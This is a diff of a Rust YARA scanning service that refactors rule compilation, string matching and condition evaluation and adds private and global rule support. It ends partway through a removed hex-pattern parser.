@@ -1,15 +1,13 @@
-use std::collections::{BTreeMap, HashMap, HashSet};
+use std::collections::BTreeMap;
 use std::sync::atomic::{AtomicU64, Ordering};
 use std::sync::{Arc, OnceLock, RwLock};
 
-use aho_corasick::{AhoCorasick, AhoCorasickBuilder, MatchKind};
 use async_trait::async_trait;
 use chrono::{DateTime, Utc};
 use gantry_markings::ClassificationEngine;
 use gantry_models::{
     ServiceSpec, ServiceStage, Signature, SignatureStatus, Stats, DEFAULT_CLASSIFICATION,
 };
-use regex::bytes::{Regex, RegexBuilder};
 use serde::Serialize;
 use sha2::{Digest, Sha256};
 
@@ -17,29 +15,21 @@ use crate::sdk::{
     heuristic_def, section_heuristic, service_spec, GantryService, ResultBuilder,
     ScanEngineAvailability, SectionBuilder, ServiceOutput, ServiceRequest,
 };
+use crate::yara_condition::{Answer, Condition, Subject};
+use crate::yara_strings::{
+    next_char_len, parse_quoted_bytes, parse_strings_section, read_ident, skip_ws, Patterns,
+};
+pub use crate::yara_strings::{HexToken, StringPatternKind, YaraStringDef};
 
 const SERVICE_NAME: &str = "YaraScanner";
 const SERVICE_VERSION: &str = "0.1.0";
 /// Matches kept per string, unless a rule counts further than this.
 const MAX_MATCHES_PER_STRING: usize = 50;
 const MAX_COUNTED_MATCHES: usize = 10_000;
-const MAX_HEX_JUMP: usize = 4096;
-const MAX_HEX_TOKENS: usize = 1024;
-const MAX_HEX_STEPS: usize = 50_000;
-const MAX_HEX_TOTAL_STEPS: usize = 500_000;
-const MAX_HEX_STACK_FRAMES: usize = 8192;
-const MAX_COND_DEPTH: usize = 64;
-const MAX_COND_TOKENS: usize = 2048;
-const MAX_STRINGS_PER_RULE: usize = 512;
-const MAX_STRING_LITERAL_BYTES: usize = 65_536;
 const MAX_RULES_PER_SOURCE: usize = 500;
 const MAX_RULES_PER_RULESET: usize = 5_000;
 const MAX_TOTAL_STRINGS_PER_RULESET: usize = 25_000;
-const MAX_REGEXES_PER_RULE: usize = 32;
-const MAX_TOTAL_REGEXES_PER_RULESET: usize = 256;
-const MAX_REGEX_SIZE_LIMIT: usize = 512 * 1024;
 const MAX_YARA_SCAN_BYTES: usize = 32 * 1024 * 1024;
-const MAX_AC_EVENTS: usize = 2_000_000;
 const MIN_YARA_SCORE: i32 = 0;
 const MAX_YARA_SCORE: i32 = 2000;
 
@@ -51,44 +41,6 @@ pub enum MetaValue {
     Bool(bool),
 }
 
-/// Hex byte pattern token for YARA `{ ... }` strings.
-#[derive(Debug, Clone, PartialEq, Eq)]
-pub enum HexToken {
-    /// Exact byte match.
-    Byte(u8),
-    /// Masked nibble match `(value, mask)` e.g. `4?` -> `(0x40, 0xF0)`.
-    Masked(u8, u8),
-    /// Any single byte (`??`).
-    Any,
-    /// Variable jump `[min-max]` bytes.
-    Jump(usize, usize),
-}
-
-/// Kind of pattern declared in a YARA `strings:` section.
-#[derive(Debug, Clone)]
-pub enum StringPatternKind {
-    Text {
-        bytes: Vec<u8>,
-        nocase: bool,
-        ascii: bool,
-        wide: bool,
-        fullword: bool,
-    },
-    Hex(Vec<HexToken>),
-    Regex {
-        pattern: String,
-        nocase: bool,
-        wide: bool,
-    },
-}
-
-/// One `$id = ...` declaration in a YARA rule.
-#[derive(Debug, Clone)]
-pub struct YaraStringDef {
-    pub id: String,
-    pub kind: StringPatternKind,
-}
-
 /// A parsed YARA rule ready for evaluation.
 #[derive(Debug, Clone)]
 pub struct YaraRule {
@@ -97,6 +49,10 @@ pub struct YaraRule {
     pub meta: BTreeMap<String, MetaValue>,
     pub strings: Vec<YaraStringDef>,
     pub condition: String,
+    /// Only there for other rules in the same source to refer to.
+    pub is_private: bool,
+    /// Rules in the same source only match if this one does.
+    pub is_global: bool,
 }
 
 /// Single match offset & snippet for a YARA string identifier.
@@ -302,32 +258,6 @@ impl Default for CompiledSignatureMeta {
     }
 }
 
-#[derive(Debug)]
-struct LiteralTarget {
-    slot: usize,
-    exact_bytes: Vec<u8>,
-    nocase: bool,
-    fullword: bool,
-    limit: usize,
-}
-
-#[derive(Debug)]
-enum CompiledString {
-    /// Matched via the shared Aho-Corasick automaton (text ascii/wide or pure-byte hex).
-    AhoCorasick {
-        ascii_slot: Option<usize>,
-        wide_slot: Option<usize>,
-    },
-    /// Hex pattern with wildcards, masked nibbles, or jumps (pre-compiled linear-time regex
-    /// with iterative explicit-stack fallback when regex exceeds size budget).
-    Hex {
-        tokens: Vec<HexToken>,
-        compiled_regex: Option<Regex>,
-    },
-    /// Pre-compiled regex (`None` if compilation failed or exceeded `MAX_REGEX_SIZE_LIMIT`).
-    Regex { regex: Option<Regex>, wide: bool },
-}
-
 struct ScanOutcome {
     hits: Vec<(RuleMatch, CompiledSignatureMeta)>,
     truncated: bool,
@@ -338,35 +268,27 @@ struct ScanOutcome {
 struct CompiledRule {
     rule: YaraRule,
     sig_meta: CompiledSignatureMeta,
-    string_order: Vec<String>,
-    condition_tokens: Result<Vec<CondTok>, String>,
-    compiled_strings: Vec<CompiledString>,
-    /// How many matches of each string are kept.
-    match_limit: usize,
+    /// Rules of one source have the same number.
+    source: usize,
+    condition: Result<Condition, String>,
+    /// The numbers of its strings.
+    strings: std::ops::Range<usize>,
 }
 
-/// Pre-compiled YARA ruleset storing parsed rules, pre-compiled regexes,
-/// pre-tokenized conditions, and an Aho-Corasick multi-pattern prefilter for
-/// single-pass literal/ASCII/nocase/wide byte matching.
+/// Rules that are ready to be used: parsed conditions, and the strings of all of them prepared for
+/// one pass over a file.
 #[derive(Debug)]
 pub struct CompiledYaraRuleset {
     rules: Vec<CompiledRule>,
-    ac: Option<AhoCorasick>,
-    targets_by_pattern: Vec<Vec<LiteralTarget>>,
-    num_slots: usize,
-    regex_count: usize,
+    patterns: Patterns,
     /// Deployed rules or patterns that will never match, so a scan does not cover them.
     unusable: Vec<String>,
 }
 
 impl CompiledYaraRuleset {
-    /// Compile already-parsed [`YaraRule`]s into a reusable ruleset.
+    /// Compile already-parsed [`YaraRule`]s of one source into a reusable ruleset.
     pub fn compile(rules: Vec<YaraRule>) -> Self {
-        let entries = rules
-            .into_iter()
-            .map(|r| (r, CompiledSignatureMeta::default()))
-            .collect();
-        Self::compile_entries(entries, Vec::new())
+        Self::compile_entries(vec![(rules, CompiledSignatureMeta::default())], Vec::new())
     }
 
     /// Parse and compile all deployed YARA [`Signature`]s into a reusable ruleset.
@@ -394,67 +316,34 @@ impl CompiledYaraRuleset {
                 classification: sig.classification.clone(),
                 description: sig.description.clone(),
             };
-            for rule in parsed {
-                entries.push((rule, meta.clone()));
-            }
+            entries.push((parsed, meta));
         }
         Self::compile_entries(entries, unusable)
     }
 
     fn compile_entries(
-        entries: Vec<(YaraRule, CompiledSignatureMeta)>,
+        sources: Vec<(Vec<YaraRule>, CompiledSignatureMeta)>,
         mut unusable: Vec<String>,
     ) -> Self {
-        let mut pattern_to_id: HashMap<Vec<u8>, usize> = HashMap::new();
-        let mut patterns: Vec<Vec<u8>> = Vec::new();
-        let mut targets_by_pattern: Vec<Vec<LiteralTarget>> = Vec::new();
-        let mut num_slots = 0usize;
-        let mut regex_count = 0usize;
-        let mut hex_regex_count = 0usize;
+        let mut patterns = Patterns::default();
         let mut total_strings = 0usize;
-        let mut compiled_rules = Vec::with_capacity(entries.len().min(MAX_RULES_PER_RULESET));
+        let mut compiled_rules: Vec<CompiledRule> = Vec::new();
+        let rules = sources
+            .into_iter()
+            .enumerate()
+            .flat_map(|(source, (rules, meta))| {
+                rules.into_iter().map(move |r| (source, r, meta.clone()))
+            });
 
-        let mut register_literal =
-            |exact_bytes: Vec<u8>, nocase: bool, fullword: bool, limit: usize| -> usize {
-                let slot = num_slots;
-                num_slots += 1;
-                let lower_key: Vec<u8> = exact_bytes.iter().map(u8::to_ascii_lowercase).collect();
-                let pid = if let Some(&existing) = pattern_to_id.get(&lower_key) {
-                    existing
-                } else {
-                    let next_id = patterns.len();
-                    pattern_to_id.insert(lower_key.clone(), next_id);
-                    patterns.push(lower_key);
-                    targets_by_pattern.push(Vec::new());
-                    next_id
-                };
-                targets_by_pattern[pid].push(LiteralTarget {
-                    slot,
-                    exact_bytes,
-                    nocase,
-                    fullword,
-                    limit,
-                });
-                slot
-            };
-
-        for (rule, sig_meta) in entries {
+        let mut earlier_names = (0, Vec::new());
+        for (source, rule, sig_meta) in rules {
             if compiled_rules.len() >= MAX_RULES_PER_RULESET {
-                tracing::warn!(
-                    limit = MAX_RULES_PER_RULESET,
-                    "YARA ruleset exceeded maximum rule cap; skipping remaining rules"
-                );
                 unusable.push(format!(
                     "rules after the first {MAX_RULES_PER_RULESET} were left out"
                 ));
                 break;
             }
             if total_strings.saturating_add(rule.strings.len()) > MAX_TOTAL_STRINGS_PER_RULESET {
-                tracing::warn!(
-                    rule = %rule.name,
-                    limit = MAX_TOTAL_STRINGS_PER_RULESET,
-                    "YARA ruleset exceeded aggregate string budget; skipping rule"
-                );
                 unusable.push(format!(
                     "rule '{}' is over the limit of {MAX_TOTAL_STRINGS_PER_RULESET} strings",
                     rule.name
@@ -463,173 +352,46 @@ impl CompiledYaraRuleset {
             }
             total_strings = total_strings.saturating_add(rule.strings.len());
 
-            let string_order: Vec<String> = rule.strings.iter().map(|s| s.id.clone()).collect();
-            let condition_tokens = tokenize_condition(&rule.condition);
-            let match_limit = match_limit(condition_tokens.as_deref().unwrap_or_default());
-            let mut compiled_strings = Vec::with_capacity(rule.strings.len());
-
+            if earlier_names.0 != source {
+                earlier_names = (source, Vec::new());
+            }
+            let condition = parse_condition(&rule, &earlier_names.1);
+            earlier_names.1.push(rule.name.clone());
+            // One more than is counted, so that `#a > 60` and `#a == 60` can be told apart.
+            let limit = condition
+                .as_ref()
+                .map_or(0, |c| c.counts_to.saturating_add(1))
+                .clamp(MAX_MATCHES_PER_STRING, MAX_COUNTED_MATCHES);
+            let mut numbers = None;
             for def in &rule.strings {
-                match &def.kind {
-                    StringPatternKind::Text {
-                        bytes,
-                        nocase,
-                        ascii,
-                        wide,
-                        fullword,
-                    } => {
-                        if bytes.is_empty() {
-                            compiled_strings.push(CompiledString::AhoCorasick {
-                                ascii_slot: None,
-                                wide_slot: None,
-                            });
-                            continue;
-                        }
-                        let ascii_slot = if *ascii {
-                            Some(register_literal(
-                                bytes.clone(),
-                                *nocase,
-                                *fullword,
-                                match_limit,
-                            ))
-                        } else {
-                            None
-                        };
-                        let wide_slot = if *wide {
-                            let mut wide_bytes = Vec::with_capacity(bytes.len() * 2);
-                            for &b in bytes {
-                                wide_bytes.push(b);
-                                wide_bytes.push(0x00);
-                            }
-                            Some(register_literal(
-                                wide_bytes,
-                                *nocase,
-                                *fullword,
-                                match_limit,
-                            ))
-                        } else {
-                            None
-                        };
-                        compiled_strings.push(CompiledString::AhoCorasick {
-                            ascii_slot,
-                            wide_slot,
-                        });
-                    }
-                    StringPatternKind::Hex(tokens) => {
-                        if !tokens.is_empty()
-                            && tokens.iter().all(|t| matches!(t, HexToken::Byte(_)))
-                        {
-                            let exact_bytes: Vec<u8> = tokens
-                                .iter()
-                                .map(|t| match t {
-                                    HexToken::Byte(b) => *b,
-                                    _ => unreachable!(),
-                                })
-                                .collect();
-                            let ascii_slot =
-                                Some(register_literal(exact_bytes, false, false, match_limit));
-                            compiled_strings.push(CompiledString::AhoCorasick {
-                                ascii_slot,
-                                wide_slot: None,
-                            });
-                        } else {
-                            let compiled_regex = if hex_regex_count < MAX_TOTAL_REGEXES_PER_RULESET
-                            {
-                                let re = compile_hex_to_regex(tokens);
-                                if re.is_some() {
-                                    hex_regex_count += 1;
-                                }
-                                re
-                            } else {
-                                None
-                            };
-                            compiled_strings.push(CompiledString::Hex {
-                                tokens: tokens.clone(),
-                                compiled_regex,
-                            });
-                        }
-                    }
-                    StringPatternKind::Regex {
-                        pattern,
-                        nocase,
-                        wide,
-                    } => {
-                        let compiled = if regex_count >= MAX_TOTAL_REGEXES_PER_RULESET {
-                            tracing::warn!(
-                                rule = %rule.name,
-                                string = %def.id,
-                                limit = MAX_TOTAL_REGEXES_PER_RULESET,
-                                "skipping YARA regex because aggregate ruleset regex budget is exhausted"
-                            );
-                            unusable.push(format!(
-                                "rule '{}' is over the limit of {MAX_TOTAL_REGEXES_PER_RULESET} regular expressions",
-                                rule.name
-                            ));
-                            None
-                        } else {
-                            match compile_yara_regex(pattern, *nocase) {
-                                Ok(re) => {
-                                    regex_count += 1;
-                                    Some(re)
-                                }
-                                Err(e) => {
-                                    tracing::warn!(
-                                        rule = %rule.name,
-                                        string = %def.id,
-                                        error = %e,
-                                        "skipping invalid or oversized YARA regex"
-                                    );
-                                    unusable.push(format!(
-                                        "rule '{}' has a pattern that cannot be used ({})",
-                                        rule.name, def.id
-                                    ));
-                                    None
-                                }
-                            }
-                        };
-                        compiled_strings.push(CompiledString::Regex {
-                            regex: compiled,
-                            wide: *wide,
-                        });
-                    }
+                let (number, problem) = patterns.add(def, limit);
+                numbers = Some((numbers.map_or(number, |(first, _)| first), number + 1));
+                if let Some(problem) = problem {
+                    unusable.push(format!(
+                        "rule '{}' has a string that cannot be used ({}: {problem})",
+                        rule.name, def.id
+                    ));
                 }
             }
-
+            let (first, end) = numbers.unwrap_or((0, 0));
             compiled_rules.push(CompiledRule {
                 rule,
                 sig_meta,
-                string_order,
-                condition_tokens,
-                compiled_strings,
-                match_limit,
+                source,
+                condition,
+                strings: first..end,
             });
         }
-
-        let ac = if patterns.is_empty() {
-            None
-        } else {
-            match AhoCorasickBuilder::new()
-                .ascii_case_insensitive(true)
-                .match_kind(MatchKind::Standard)
-                .build(&patterns)
-            {
-                Ok(automaton) => Some(automaton),
-                Err(e) => {
-                    tracing::warn!(
-                        pattern_count = patterns.len(),
-                        error = %e,
-                        "failed to build Aho-Corasick automaton; falling back to literal scan"
-                    );
-                    None
-                }
-            }
-        };
+        if let Err(problem) = patterns.build() {
+            unusable.push(problem);
+        }
+        for problem in &unusable {
+            tracing::warn!(%problem, "a deployed YARA rule cannot be used in full");
+        }
 
         Self {
             rules: compiled_rules,
-            ac,
-            targets_by_pattern,
-            num_slots,
-            regex_count,
+            patterns,
             unusable,
         }
     }
@@ -639,14 +401,14 @@ impl CompiledYaraRuleset {
         self.rules.len()
     }
 
-    /// Number of deduplicated byte literal patterns indexed in the Aho-Corasick automaton.
+    /// Number of different texts that are looked for in one pass.
     pub fn literal_pattern_count(&self) -> usize {
-        self.targets_by_pattern.len()
+        self.patterns.literal_count()
     }
 
     /// Number of pre-compiled regex patterns stored in this ruleset.
     pub fn regex_count(&self) -> usize {
-        self.regex_count
+        self.patterns.regex_count()
     }
 
     /// Scan `data` against every compiled rule in this ruleset.
@@ -662,252 +424,114 @@ impl CompiledYaraRuleset {
     where
         F: Fn(&CompiledSignatureMeta) -> bool,
     {
-        let original_file_len = data.len();
-        let mut truncated = !self.unusable.is_empty();
-        let mut truncation_reasons: Vec<String> = self.unusable.iter().take(8).cloned().collect();
-        let scan_data = if data.len() > MAX_YARA_SCAN_BYTES {
-            truncated = true;
-            truncation_reasons.push(format!(
-                "Input size ({} bytes) exceeded YARA scan limit ({MAX_YARA_SCAN_BYTES} bytes); only the first {MAX_YARA_SCAN_BYTES} bytes were scanned.",
-                data.len()
+        let file_size = data.len();
+        let mut reasons: Vec<String> = self.unusable.clone();
+        let data = if data.len() > MAX_YARA_SCAN_BYTES {
+            reasons.push(format!(
+                "the file has {file_size} bytes, and only the first {MAX_YARA_SCAN_BYTES} were scanned"
             ));
             &data[..MAX_YARA_SCAN_BYTES]
         } else {
             data
         };
 
-        let mut slot_hits: Vec<Vec<(usize, usize)>> = vec![Vec::new(); self.num_slots];
+        let is_allowed: Vec<bool> = self.rules.iter().map(|r| allow_rule(&r.sig_meta)).collect();
+        let mut is_wanted = vec![false; self.patterns.len()];
+        for (rule, is_allowed) in self.rules.iter().zip(&is_allowed) {
+            is_wanted[rule.strings.clone()].fill(*is_allowed);
+        }
+        let (matches, is_complete) = self.patterns.find(data, |string| is_wanted[string]);
+        if !is_complete {
+            reasons.push("looking for the strings of the rules took too long".to_string());
+        }
 
-        if let Some(ac) = &self.ac {
-            let mut pattern_saturated = vec![false; self.targets_by_pattern.len()];
-            let mut saturated_patterns = 0usize;
-            let mut ac_events = 0usize;
-
-            for m in ac.find_overlapping_iter(scan_data) {
-                ac_events += 1;
-                if ac_events > MAX_AC_EVENTS {
-                    truncated = true;
-                    truncation_reasons.push(format!(
-                        "Aho-Corasick prefilter hit match event cap ({MAX_AC_EVENTS}); remaining literal matches were skipped."
-                    ));
-                    break;
-                }
-                let pid = m.pattern().as_usize();
-                if pattern_saturated[pid] {
-                    continue;
-                }
-                let start = m.start();
-                let end = m.end();
-                let mut all_full = true;
-                for target in &self.targets_by_pattern[pid] {
-                    let hits = &mut slot_hits[target.slot];
-                    if hits.len() >= target.limit {
-                        continue;
-                    }
-                    if !target.nocase && &scan_data[start..end] != target.exact_bytes.as_slice() {
-                        all_full = false;
-                        continue;
-                    }
-                    if target.fullword {
-                        let left_ok = start == 0 || !is_word_byte(scan_data[start - 1]);
-                        let right_ok = end == scan_data.len() || !is_word_byte(scan_data[end]);
-                        if !left_ok || !right_ok {
-                            all_full = false;
-                            continue;
-                        }
-                    }
-                    hits.push((start, end - start));
-                    if hits.len() < target.limit {
-                        all_full = false;
-                    }
-                }
-                if all_full {
-                    pattern_saturated[pid] = true;
-                    saturated_patterns += 1;
-                    if saturated_patterns == self.targets_by_pattern.len() {
-                        break;
-                    }
-                }
+        let mut answers: Vec<Answer> = Vec::with_capacity(self.rules.len());
+        let mut source_start = 0;
+        for (index, (compiled, is_allowed)) in self.rules.iter().zip(&is_allowed).enumerate() {
+            if index > 0 && self.rules[index - 1].source != compiled.source {
+                source_start = index;
             }
-        } else if !self.targets_by_pattern.is_empty() {
-            for targets in &self.targets_by_pattern {
-                for target in targets {
-                    let mut tmp = Vec::new();
-                    find_literal_matches(
-                        scan_data,
-                        &target.exact_bytes,
-                        target.nocase,
-                        target.fullword,
-                        "",
-                        target.limit,
-                        &mut tmp,
-                    );
-                    slot_hits[target.slot].extend(tmp.into_iter().map(|m| (m.offset, m.length)));
+            let answer = if *is_allowed {
+                let subject = Subject {
+                    data,
+                    file_size,
+                    matches: &matches[compiled.strings.clone()],
+                    earlier_rules: &answers[source_start..],
+                };
+                let evaluated = compiled.condition.as_ref().map_err(String::clone);
+                evaluated.and_then(|condition| condition.evaluate(&subject))
+            } else {
+                Ok(Answer::No)
+            };
+            answers.push(answer.unwrap_or_else(|problem| {
+                reasons.push(format!(
+                    "rule '{}' could not be evaluated: {problem}",
+                    compiled.rule.name
+                ));
+                // Reported above. It must not make other rules match.
+                Answer::No
+            }));
+        }
+
+        // A global rule decides for all rules of its source.
+        for (index, compiled) in self.rules.iter().enumerate() {
+            if !compiled.rule.is_global || !is_allowed[index] || answers[index] == Answer::Yes {
+                continue;
+            }
+            let decided = answers[index];
+            for (other, answer) in self.rules.iter().zip(&mut answers) {
+                if other.source == compiled.source && *answer != Answer::No {
+                    *answer = decided;
                 }
             }
         }
 
-        let mut results = Vec::new();
-        for compiled in &self.rules {
-            if !allow_rule(&compiled.sig_meta) {
+        let mut hits = Vec::new();
+        for (compiled, answer) in self.rules.iter().zip(&answers) {
+            if compiled.rule.is_private {
                 continue;
             }
-            let toks = match &compiled.condition_tokens {
-                Ok(t) => t,
-                Err(e) => {
-                    tracing::warn!(
-                        rule = %compiled.rule.name,
-                        error = %e,
-                        "YARA rule evaluation failed"
-                    );
-                    truncated = true;
-                    truncation_reasons.push(format!(
-                        "rule '{}' could not be evaluated",
-                        compiled.rule.name
-                    ));
-                    continue;
-                }
-            };
-
-            let limit = compiled.match_limit;
-            let mut cut_short: HashSet<&str> = HashSet::new();
-            let mut match_map: BTreeMap<&str, Vec<MatchEntry>> = BTreeMap::new();
-            for (def, compiled_str) in compiled.rule.strings.iter().zip(&compiled.compiled_strings)
-            {
-                let mut entries = Vec::new();
-                match compiled_str {
-                    CompiledString::AhoCorasick {
-                        ascii_slot,
-                        wide_slot,
-                    } => {
-                        for slot in [*ascii_slot, *wide_slot].into_iter().flatten() {
-                            let hits = &slot_hits[slot];
-                            entries.extend(
-                                hits.iter()
-                                    .map(|&(offset, length)| MatchEntry::Span { offset, length }),
-                            );
-                            if hits.len() >= limit {
-                                cut_short.insert(def.id.as_str());
-                            }
+            match answer {
+                Answer::No => {}
+                Answer::Unsure => reasons.push(format!(
+                    "rule '{}' needs more matches than are kept",
+                    compiled.rule.name
+                )),
+                Answer::Yes => {
+                    let mut found = Vec::new();
+                    let strings = compiled.rule.strings.iter();
+                    for (def, matches) in strings.zip(&matches[compiled.strings.clone()]) {
+                        if def.private {
+                            continue;
                         }
+                        found.extend(matches.found.iter().map(|&(offset, length)| StringMatch {
+                            id: def.id.clone(),
+                            offset,
+                            length,
+                            snippet: format_snippet(data, offset, length),
+                        }));
                     }
-                    CompiledString::Hex {
-                        tokens,
-                        compiled_regex,
-                    } => {
-                        let (hex_hits, hex_trunc) = find_hex_matches_with_status(
-                            tokens,
-                            compiled_regex.as_ref(),
-                            &def.id,
-                            scan_data,
-                            limit,
-                        );
-                        if hex_hits.len() >= limit {
-                            cut_short.insert(def.id.as_str());
-                        }
-                        if hex_trunc {
-                            truncated = true;
-                            if truncation_reasons.len() < 16 {
-                                truncation_reasons.push(format!(
-                                    "Hex pattern {} in rule '{}' hit backtracking step budget ({MAX_HEX_TOTAL_STEPS}).",
-                                    def.id, compiled.rule.name
-                                ));
-                            }
-                        }
-                        for m in hex_hits {
-                            entries.push(MatchEntry::Full(m));
-                        }
-                    }
-                    CompiledString::Regex { regex, wide } => {
-                        if let Some(re) = regex {
-                            for m in
-                                find_regex_matches_compiled(re, *wide, &def.id, scan_data, limit)
-                            {
-                                entries.push(MatchEntry::Full(m));
-                            }
-                            if entries.len() >= limit {
-                                cut_short.insert(def.id.as_str());
-                            }
-                        }
-                    }
-                }
-                if entries.is_empty() {
-                    match_map.remove(def.id.as_str());
-                } else {
-                    match_map.insert(def.id.as_str(), entries);
-                }
-            }
-
-            let mut eval = CondEval {
-                toks,
-                pos: 0,
-                depth: 0,
-                data: scan_data,
-                original_file_len,
-                string_order: &compiled.string_order,
-                matches: &match_map,
-                cut_short: &cut_short,
-                assume: false,
-                unsure: false,
-            };
-            let mut verdict = eval.parse_condition();
-            // Some matches were not kept. If they could turn this into a match, say so.
-            if eval.unsure && verdict.as_ref().is_ok_and(|v| !v.as_bool()) {
-                (eval.pos, eval.assume) = (0, true);
-                if eval.parse_condition().is_ok_and(EvalVal::as_bool) {
-                    truncated = true;
-                    truncation_reasons.push(format!(
-                        "rule '{}' needs more matches than are kept",
-                        compiled.rule.name
-                    ));
-                }
-                verdict = Ok(EvalVal::Bool(false));
-            }
-            match verdict {
-                Ok(val) if val.as_bool() => {
-                    let mut flat = Vec::new();
-                    for (id, hits) in match_map {
-                        for entry in hits {
-                            flat.push(entry.into_string_match(id, scan_data));
-                        }
-                    }
-                    flat.sort_by_key(|m| m.offset);
-                    results.push((
-                        RuleMatch {
-                            rule: compiled.rule.clone(),
-                            matches: flat,
-                        },
-                        compiled.sig_meta.clone(),
-                    ));
-                }
-                Ok(_) => {}
-                Err(e) => {
-                    tracing::warn!(
-                        rule = %compiled.rule.name,
-                        error = %e,
-                        "YARA rule evaluation failed"
-                    );
-                    truncated = true;
-                    truncation_reasons.push(format!(
-                        "rule '{}' could not be evaluated",
-                        compiled.rule.name
-                    ));
+                    found.sort_by_key(|m| m.offset);
+                    let hit = RuleMatch {
+                        rule: compiled.rule.clone(),
+                        matches: found,
+                    };
+                    hits.push((hit, compiled.sig_meta.clone()));
                 }
             }
         }
 
         ScanOutcome {
-            hits: results,
-            truncated,
-            truncation_reasons,
+            hits,
+            truncated: !reasons.is_empty(),
+            truncation_reasons: reasons,
         }
     }
 }
 
-fn next_char_len(s: &str, idx: usize) -> usize {
-    s.get(idx..)
-        .and_then(|tail| tail.chars().next())
-        .map_or(1, char::len_utf8)
+fn parse_condition(rule: &YaraRule, earlier_rules: &[String]) -> Result<Condition, String> {
+    let strings: Vec<String> = rule.strings.iter().map(|s| s.id.clone()).collect();
+    Condition::parse(&rule.condition, &strings, earlier_rules)
 }
 
 /// Strip `//` and `/* ... */` comments outside quoted strings and `/regex/` literals.
@@ -1023,18 +647,22 @@ pub fn parse_yara_rules(source: &str) -> Result<Vec<YaraRule>, String> {
         if pos >= len {
             break;
         }
-        // Skip optional `private` / `global` modifiers
-        loop {
-            let word = peek_ident(&cleaned, pos);
-            if matches!(word.as_deref(), Some("private" | "global")) {
-                pos += word.unwrap().len();
-                skip_ws(bytes, &mut pos);
-            } else {
-                break;
+        let (mut is_private, mut is_global) = (false, false);
+        let kw = loop {
+            skip_ws(bytes, &mut pos);
+            match read_ident(&cleaned, &mut pos).as_deref() {
+                Some("private") => is_private = true,
+                Some("global") => is_global = true,
+                Some("import") => {
+                    // Conditions that use a module are refused. A rule that does not need it works.
+                    skip_ws(bytes, &mut pos);
+                    parse_quoted_bytes(&cleaned, &mut pos)?;
+                }
+                Some(word) => break word.to_string(),
+                None if pos >= len && rules.is_empty() => return Ok(rules),
+                None => return Err(format!("expected 'rule' at byte {pos}")),
             }
-        }
-        let kw = read_ident(&cleaned, &mut pos)
-            .ok_or_else(|| format!("expected 'rule' at byte {pos}"))?;
+        };
         if kw != "rule" {
             return Err(format!("expected 'rule', found '{kw}' at byte {pos}"));
         }
@@ -1074,35 +702,15 @@ pub fn parse_yara_rules(source: &str) -> Result<Vec<YaraRule>, String> {
                 "YARA source exceeds maximum rule limit ({MAX_RULES_PER_SOURCE})"
             ));
         }
-        let rule = parse_rule_body(name, tags, body)?;
+        let mut rule = parse_rule_body(name, tags, body)?;
+        if rules.iter().any(|r: &YaraRule| r.name == rule.name) {
+            return Err(format!("rule '{}' is defined twice", rule.name));
+        }
+        (rule.is_private, rule.is_global) = (is_private, is_global);
         rules.push(rule);
     }
 
     Ok(rules)
-}
-
-fn skip_ws(bytes: &[u8], pos: &mut usize) {
-    while *pos < bytes.len() && bytes[*pos].is_ascii_whitespace() {
-        *pos += 1;
-    }
-}
-
-fn peek_ident(s: &str, pos: usize) -> Option<String> {
-    let mut p = pos;
-    read_ident(s, &mut p)
-}
-
-fn read_ident(s: &str, pos: &mut usize) -> Option<String> {
-    let bytes = s.as_bytes();
-    let start = *pos;
-    while *pos < bytes.len() && (bytes[*pos].is_ascii_alphanumeric() || bytes[*pos] == b'_') {
-        *pos += 1;
-    }
-    if *pos > start {
-        Some(s[start..*pos].to_string())
-    } else {
-        None
-    }
 }
 
 fn find_matching_brace(s: &str, open_pos: usize) -> Option<usize> {
@@ -1195,7 +803,8 @@ fn parse_rule_body(name: String, tags: Vec<String>, body: &str) -> Result<YaraRu
     }
 
     let meta = parse_meta_section(meta_slice);
-    let strings = parse_strings_section(strings_slice)?;
+    let strings =
+        parse_strings_section(strings_slice).map_err(|e| format!("rule '{name}': {e}"))?;
 
     Ok(YaraRule {
         name,
@@ -1203,6 +812,8 @@ fn parse_rule_body(name: String, tags: Vec<String>, body: &str) -> Result<YaraRu
         meta,
         strings,
         condition: cond_slice.to_string(),
+        is_private: false,
+        is_global: false,
     })
 }
 
@@ -1349,297 +960,6 @@ fn parse_meta_section(src: &str) -> BTreeMap<String, MetaValue> {
     map
 }
 
-fn parse_quoted_bytes(src: &str, pos: &mut usize) -> Result<Vec<u8>, String> {
-    let bytes = src.as_bytes();
-    if *pos >= bytes.len() || bytes[*pos] != b'"' {
-        return Err("expected '\"'".to_string());
-    }
-    *pos += 1;
-    let mut out = Vec::new();
-    while *pos < bytes.len() {
-        let b = bytes[*pos];
-        if b == b'"' {
-            *pos += 1;
-            return Ok(out);
-        }
-        if out.len() >= MAX_STRING_LITERAL_BYTES {
-            return Err(format!(
-                "string literal exceeds maximum length ({MAX_STRING_LITERAL_BYTES} bytes)"
-            ));
-        }
-        if b == b'\\' && *pos + 1 < bytes.len() {
-            *pos += 1;
-            let esc = bytes[*pos];
-            match esc {
-                b'n' => out.push(b'\n'),
-                b'r' => out.push(b'\r'),
-                b't' => out.push(b'\t'),
-                b'\\' => out.push(b'\\'),
-                b'"' => out.push(b'"'),
-                b'x' if *pos + 2 < bytes.len()
-                    && bytes[*pos + 1].is_ascii_hexdigit()
-                    && bytes[*pos + 2].is_ascii_hexdigit() =>
-                {
-                    let hex_str = &src[*pos + 1..*pos + 3];
-                    if let Ok(v) = u8::from_str_radix(hex_str, 16) {
-                        out.push(v);
-                        *pos += 2;
-                    } else {
-                        out.push(b'x');
-                    }
-                }
-                other => out.push(other),
-            }
-            *pos += 1;
-        } else {
-            out.push(b);
-            *pos += 1;
-        }
-    }
-    Err("unterminated string literal".to_string())
-}
-
-fn parse_hex_pattern(inner: &str) -> Result<Vec<HexToken>, String> {
-    let mut tokens = Vec::new();
-    let bytes = inner.as_bytes();
-    let mut i = 0;
-    while i < bytes.len() {
-        while i < bytes.len() && bytes[i].is_ascii_whitespace() {
-            i += 1;
-        }
-        if i >= bytes.len() {
-            break;
-        }
-        if tokens.len() >= MAX_HEX_TOKENS {
-            return Err(format!(
-                "hex pattern exceeds maximum token limit ({MAX_HEX_TOKENS})"
-            ));
-        }
-        if bytes[i] == b'[' {
-            let start = i + 1;
-            let end = inner[start..]
-                .find(']')
-                .map(|o| start + o)
-                .ok_or_else(|| "unclosed '[' in hex pattern".to_string())?;
-            let spec = inner[start..end].trim();
-            if let Some((a, b)) = spec.split_once('-') {
-                let min = a.trim().parse::<usize>().unwrap_or(0).min(MAX_HEX_JUMP);
-                let max = b
-                    .trim()
-                    .parse::<usize>()
-                    .unwrap_or(min.max(64))
-                    .clamp(min, MAX_HEX_JUMP);
